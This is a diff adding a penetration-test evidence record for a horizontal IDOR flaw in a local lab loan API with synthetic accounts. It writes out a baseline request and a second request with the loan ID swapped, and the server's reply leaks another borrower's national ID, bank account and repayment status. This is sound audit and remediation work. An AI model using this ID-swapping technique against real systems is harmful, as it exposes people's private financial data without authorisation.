@@ -1,0 +1,54 @@
+# Evidence Capture: TP-03 / MOD-02 — Horizontal IDOR on Borrower Record (Synthetic Lab Sample)
+# Target: http://127.0.0.1:3000 (OWASP Juice Shop / local API lab — synthetic accounts)
+# Authenticated Session: borrower_a@lab.local (user_id=101, own loan_id=1001)
+# Victim Synthetic Record: borrower_b@lab.local (user_id=102, loan_id=1002)
+# Linked Control: CM-04 (ISO 27001 A.5.15 | NIST CSF 2.0 PR.AA-05)
+# Linked Risk: R-04 (Missing object-level ownership checks / horizontal IDOR)
+# Linked Finding: F-02
+
+=== BASELINE: borrower_a REQUESTS OWN RECORD (loan_id=1001) ===
+--- REQUEST ---
+GET /api/loans/1001 HTTP/1.1
+Host: 127.0.0.1:3000
+Authorization: Bearer <SYNTHETIC_JWT_BORROWER_A_REDACTED>
+Accept: application/json
+
+--- RESPONSE ---
+HTTP/1.1 200 OK
+Content-Type: application/json; charset=utf-8
+Date: Sat, 26 Dec 2026 09:22:14 GMT
+
+{
+  "loan_id": 1001,
+  "owner_user_id": 101,
+  "borrower_name": "Borrower A (Synthetic)",
+  "national_id_masked": "SYN-NID-000101",
+  "bank_account": "SYN-BANK-8800101",
+  "repayment_status": "on_time",
+  "balance_due_bdt": 12500
+}
+
+=== IDOR TEST: borrower_a CHANGES loan_id=1001 -> loan_id=1002 (borrower_b) ===
+--- REQUEST ---
+GET /api/loans/1002 HTTP/1.1
+Host: 127.0.0.1:3000
+Authorization: Bearer <SYNTHETIC_JWT_BORROWER_A_REDACTED>
+Accept: application/json
+
+--- RESPONSE ---
+HTTP/1.1 200 OK
+Content-Type: application/json; charset=utf-8
+Date: Sat, 26 Dec 2026 09:22:19 GMT
+
+{
+  "loan_id": 1002,
+  "owner_user_id": 102,
+  "borrower_name": "Borrower B (Synthetic)",
+  "national_id_masked": "SYN-NID-000102",
+  "bank_account": "SYN-BANK-8800102",
+  "repayment_status": "overdue_14d",
+  "balance_due_bdt": 34000
+}
+
+# RESULT: FAIL — Server returned HTTP 200 OK with borrower_b's synthetic national ID,
+# bank account, and repayment history to borrower_a instead of HTTP 403 Forbidden / 404.
